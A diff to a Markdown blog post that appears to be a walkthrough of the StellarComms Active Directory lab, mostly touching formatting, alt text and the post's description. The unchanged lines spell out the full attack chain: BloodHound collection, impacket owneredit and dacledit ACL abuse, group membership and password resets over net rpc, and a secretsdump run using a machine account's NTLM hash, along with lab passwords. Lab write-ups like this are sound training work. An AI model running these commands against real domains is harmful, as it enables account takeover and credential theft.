@@ -1,7 +1,7 @@
 ---
 title: StellarComms Walkthrough
-description: "StellarComms lab walkthrough"
-date: 2026-12-07 12:00:00 +0000
+description: "StellarComms lab walkthrough: FTP default credentials, Bloodhound ACL abuse (WriteOwner, WriteDACL), gMSA password read and secretsdump to reach Administrator."
+date: 2026-12-18 00:00:00 +0000
 categories: [Active Directory Hacking, Windows Hacking]
 tags: [AD, Windows, Credential Harvesting, Password Spraying, Stellar Logs, ]
 media_subpath: /assets/img/stellercomms-walkthrough/
@@ -10,43 +10,44 @@ render_with_liquid: false
 
 ## Machine Specific Summary
 
-* [] Nmap the Target
-* [] Enumeration
-    * [] FTP
-        * [] Dump all data into our Local Machine.
-        * [] Here we found Default password for `junior.analyst`.
-    * [] SMB
-        * [] Found `junior.analyst` credential were correct.
-            * [] Bloodhound data Exfilteration
-            * [] Export all users from Domain.
-            * [] Performed `AsRepRoastng` and `Kerberaosting` but failed.
-    * [] HTTP
-        * [] Web application running serves no purpose.
-    * [] Bloodhound
-        * [] `Junior.Analyst` had WriteOwner access over `StellarOps-Control` group.
-            * [] Became owner of the Group.
-            * [] Added `junior.analyst` to the group.
-        * [] Found out that `StellarOps-Control` group members has `ForcedPasswordChange` access over `ops.controller`.
-            * [] Changed the `ops.controller` passowrd.
-* [] Initial Access
-    * [] Got Winrm Access via `ops.controller` user.
-* [] Privilege Escalation to Administrator
-    * [] Found Password by using Stealer Logs technique using the tool. ![Firepwd](https://github.com/lclevy/firepwd)
-        * [] Credentials found = `astro.researcher`.
-    * [] Found `astro.researcher` has `WriteDacl` privilege over `Eng.Payload` user.
-        * [] We use Linux Impacket tool that Grant us Full Control, with the help of dacledit of impacket attackers can successfully modify the DACL.
-        * [] After This forced Password change the `eng.payload` user because `targettedkerberoast` failed.
+* [ ] Nmap the Target
+* [ ] Enumeration
+    * [ ] FTP
+        * [ ] Dump all data into our Local Machine.
+        * [ ] Here we found Default password for `junior.analyst`.
+    * [ ] SMB
+        * [ ] Found `junior.analyst` credential were correct.
+            * [ ] Bloodhound data Exfilteration
+            * [ ] Export all users from Domain.
+            * [ ] Performed `AsRepRoastng` and `Kerberaosting` but failed.
+    * [ ] HTTP
+        * [ ] Web application running serves no purpose.
+    * [ ] Bloodhound
+        * [ ] `Junior.Analyst` had WriteOwner access over `StellarOps-Control` group.
+            * [ ] Became owner of the Group.
+            * [ ] Added `junior.analyst` to the group.
+        * [ ] Found out that `StellarOps-Control` group members has `ForcedPasswordChange` access over `ops.controller`.
+            * [ ] Changed the `ops.controller` passowrd.
+* [ ] Initial Access
+    * [ ] Got Winrm Access via `ops.controller` user.
+* [ ] Privilege Escalation to Administrator
+    * [ ] Found Password by using Stealer Logs technique using the tool. [Firepwd](https://github.com/lclevy/firepwd)
+        * [ ] Credentials found = `astro.researcher`.
+    * [ ] Found `astro.researcher` has `WriteDacl` privilege over `Eng.Payload` user.
+        * [ ] We use Linux Impacket tool that Grant us Full Control, with the help of dacledit of impacket attackers can successfully modify the DACL.
+        * [ ] After This forced Password change the `eng.payload` user because `targettedkerberoast` failed.
     * `eng.payload` has `ReadGMSAPassword` access over `SATLINK-SERVICE$` Computer/device.
-        * [] using `nxc` ldap --gmsa flag we got `SATLINK-SERVICE$` NTLM hash.
-    * []  `SATLINK-SERVICE$` has `GetChangesAll` access over DC.
+        * [ ] using `nxc` ldap --gmsa flag we got `SATLINK-SERVICE$` NTLM hash.
+    * [ ] `SATLINK-SERVICE$` has `GetChangesAll` access over DC.
         * Dump all credentials via `impacket-secretsdump`.
-    * [] Shell as Administrator via evil-winrm.
-        * [] Found Root.txt.
+    * [ ] Shell as Administrator via evil-winrm.
+        * [ ] Found Root.txt.
+
 ---
 
 ## We are given with.
 
-![alt text](image.png)
+![We are given with - StellarComms walkthrough, screenshot 1](image.png){: width="1070" height="260" }
 
 ---
 
@@ -201,151 +202,151 @@ OS and Service detection performed. Please report any incorrect results at https
 
 Anonymous Login Successfull
 
-![alt text](image-3.png)
+![FTP - StellarComms walkthrough, screenshot 2](image-3.png){: width="867" height="414" }
 
 Extracted all data
 
-![alt text](image-4.png)
+![FTP - StellarComms walkthrough, screenshot 3](image-4.png){: width="939" height="582" }
 
 Found Default Password
 
-![alt text](image-7.png)
+![FTP - StellarComms walkthrough, screenshot 4](image-7.png){: width="1920" height="1003" }
 
 Webshell Upload Failed
 
-![alt text](image-2.png)
+![FTP - StellarComms walkthrough, screenshot 5](image-2.png){: width="924" height="565" }
 
 ### HTTP
 
 Nothing very serious
 
-![alt text](image-1.png)
+![HTTP - StellarComms walkthrough, screenshot 6](image-1.png){: width="1920" height="1002" }
 
 ### Setting hosts
 
-![alt text](image-5.png)
+![Setting hosts - StellarComms walkthrough, screenshot 7](image-5.png){: width="682" height="126" }
 
-![alt text](image-6.png)
+![Setting hosts - StellarComms walkthrough, screenshot 8](image-6.png){: width="940" height="138" }
 
 ### Found the working credentials.
 
-![alt text](image-8.png)
+![Found the working credentials - StellarComms walkthrough, screenshot 9](image-8.png){: width="951" height="115" }
 
 #### Exporting all users
 
-![alt text](image-9.png)
+![Exporting all users - StellarComms walkthrough, screenshot 10](image-9.png){: width="961" height="567" }
 
 #### Bloodhound Exfilteration Data
 
 ```bloodhound-python -u 'junior.analyst' -p 'Galaxy123!' -d 'stellarcomms.local' -ns 10.1.126.28 -c ALL --zip --dns-tcp```
 
-![alt text](image-11.png)
+![Bloodhound Exfilteration Data - StellarComms walkthrough, screenshot 11](image-11.png){: width="947" height="420" }
 
 ##### Juinor Analyst has writeOwner access over stealer-control
 
-![alt text](image-10.png)
+![Juinor Analyst has writeOwner access over stealer-control - StellarComms walkthrough, screenshot 12](image-10.png){: width="1628" height="872" }
 
 ```
 impacket-owneredit -action write -new-owner 'junior.analyst' -target-dn 'CN=STELLAROPS-CONTROL,CN=USERS,DC=STELLARCOMMS,DC=LOCAL' 'stellarcomms.local'/'junior.analyst':'Galaxy123!' -dc-ip 10.1.126.28
 ```
 
-![alt text](image-12.png)
+![Juinor Analyst has writeOwner access over stealer-control - StellarComms walkthrough, screenshot 13](image-12.png){: width="950" height="214" }
 
 ```
 impacket-dacledit -action 'write' -rights 'WriteMembers' -principal 'junior.analyst' -target-dn 'CN=STELLAROPS-CONTROL,CN=USERS,DC=STELLARCOMMS,DC=LOCAL' 'stellarcomms.local'/'junior.analyst':'Galaxy123!' -dc-ip 10.1.126.28
 ```
 
-![alt text](image-13.png)
+![Juinor Analyst has writeOwner access over stealer-control - StellarComms walkthrough, screenshot 14](image-13.png){: width="953" height="234" }
 
 Adding ourself as a member of the group
 
 `net rpc group addmem "STELLAROPS-CONTROL" junior.analyst -U stellarcomms.local/junior.analyst%'Galaxy123!' -S 10.1.126.28`
 
-![alt text](image-14.png)
+![Juinor Analyst has writeOwner access over stealer-control - StellarComms walkthrough, screenshot 15](image-14.png){: width="942" height="148" }
 
 ##### ForcedPasswordChange over ops.controller
 
-![alt text](image-15.png)
+![ForcedPasswordChange over ops.controller - StellarComms walkthrough, screenshot 16](image-15.png){: width="1615" height="750" }
 
 Password Changed
 
 `net rpc password "ops.controller" "newP@ssword2022" -U stellarcomms.local/junior.analyst%'Galaxy123!' -S 10.1.126.28`
 
-![alt text](image-16.png)
+![ForcedPasswordChange over ops.controller - StellarComms walkthrough, screenshot 17](image-16.png){: width="935" height="137" }
 
 Got Winrm Access
 
-![alt text](image-17.png)
+![ForcedPasswordChange over ops.controller - StellarComms walkthrough, screenshot 18](image-17.png){: width="961" height="392" }
 
 ## Intial Access
 
-![alt text](image-18.png)
+![Intial Access - StellarComms walkthrough, screenshot 19](image-18.png){: width="942" height="301" }
 
-![alt text](image-19.png)
+![Intial Access - StellarComms walkthrough, screenshot 20](image-19.png){: width="928" height="645" }
 
 ### Evil-winrm Enumeration
 
 Nothing
 
-![alt text](image-20.png)
+![Evil-winrm Enumeration - StellarComms walkthrough, screenshot 21](image-20.png){: width="709" height="222" }
 
 Stealer Logs
 
-![alt text](image-21.png)
+![Evil-winrm Enumeration - StellarComms walkthrough, screenshot 22](image-21.png){: width="970" height="227" }
 
-![alt text](image-22.png)
+![Evil-winrm Enumeration - StellarComms walkthrough, screenshot 23](image-22.png){: width="941" height="493" }
 
 ### Found Password of astro
 
-![alt text](image-23.png)
+![Found Password of astro - StellarComms walkthrough, screenshot 24](image-23.png){: width="886" height="168" }
 
 #### Bloodhound Enumeration
 
 `astro.researcher` has WriteDACL access over `eng.payload`. 
 
-![alt text](image-24.png)
+![Bloodhound Enumeration - StellarComms walkthrough, screenshot 25](image-24.png){: width="1611" height="815" }
 
 ```
 impacket-dacledit -action 'write' -rights 'FullControl' -principal 'astro.researcher' -target 'eng.payload' 'stellarcomms.local'/'astro.researcher':'Cosmos@42' -dc-ip 10.1.126.28
 ```
 
-![alt text](image-25.png)
+![Bloodhound Enumeration - StellarComms walkthrough, screenshot 26](image-25.png){: width="939" height="218" }
 
 #### Targetted Kerberoasting
 
-![alt text](image-26.png)
+![Targetted Kerberoasting - StellarComms walkthrough, screenshot 27](image-26.png){: width="928" height="602" }
 
 Failed.
 
-![alt text](image-27.png)
+![Targetted Kerberoasting - StellarComms walkthrough, screenshot 28](image-27.png){: width="870" height="172" }
 
 #### Forced Password Change Succeded
 
-![alt text](image-28.png)
+![Forced Password Change Succeded - StellarComms walkthrough, screenshot 29](image-28.png){: width="932" height="143" }
 
 ### `eng.payload` has `ReadGMSAPassword` rights over `SATLINK-SERVICES` COmputer.
 
 We will use `--gmsa` flag in nxc.
 
-![alt text](image-29.png)
+![eng.payload has ReadGMSAPassword rights over SATLINK-SERVICES COmputer - StellarComms walkthrough, screenshot 30](image-29.png){: width="936" height="196" }
 
 `SATLINK-SERVICE$` auth successfull
 
-![alt text](image-30.png)
+![eng.payload has ReadGMSAPassword rights over SATLINK-SERVICES COmputer - StellarComms walkthrough, screenshot 31](image-30.png){: width="938" height="148" }
 
 #### SATLINK-SERVICE$ privileges.
 
 GetChangesInFilteredSet
 
-![alt text](image-31.png)
+![SATLINK-SERVICE$ privileges - StellarComms walkthrough, screenshot 32](image-31.png){: width="1575" height="602" }
 
 `GetChangesAll` - Secret Dumping Privilege Access.
 
-![alt text](image-32.png)
+![SATLINK-SERVICE$ privileges - StellarComms walkthrough, screenshot 33](image-32.png){: width="1612" height="795" }
 
 `GetChanges` - Secret Dumping Privilege Access.
 
-![alt text](image-33.png)
+![SATLINK-SERVICE$ privileges - StellarComms walkthrough, screenshot 34](image-33.png){: width="1637" height="828" }
 
 ```
 impacket-secretsdump 'stellarcomms.local'/'SATLINK-SERVICE$'@10.1.126.28 -hashes ':79bf1bf9a74835490754ff7e4ea0c1d5'
@@ -394,18 +395,18 @@ SATLINK-SERVICE$:des-cbc-md5:679149b3e9da672a
 [*] Cleaning up...
 ```
 
-![alt text](image-34.png)
+![SATLINK-SERVICE$ privileges - StellarComms walkthrough, screenshot 35](image-34.png){: width="941" height="130" }
 
 ## Admin Access via Evil-winrm
 
-![alt text](image-35.png)
+![Admin Access via Evil-winrm - StellarComms walkthrough, screenshot 36](image-35.png){: width="940" height="137" }
 
-![alt text](image-37.png)
+![Admin Access via Evil-winrm - StellarComms walkthrough, screenshot 37](image-37.png){: width="934" height="301" }
 
-![alt text](image-38.png)
+![Admin Access via Evil-winrm - StellarComms walkthrough, screenshot 38](image-38.png){: width="911" height="797" }
 
 ## Nt Authority Access - Failed
 
-![alt text](image-36.png)
+![Nt Authority Access - Failed - StellarComms walkthrough, screenshot 39](image-36.png){: width="942" height="313" }
 
-![alt text](image-39.png)
+![Nt Authority Access - Failed - StellarComms walkthrough, screenshot 40](image-39.png){: width="920" height="268" }
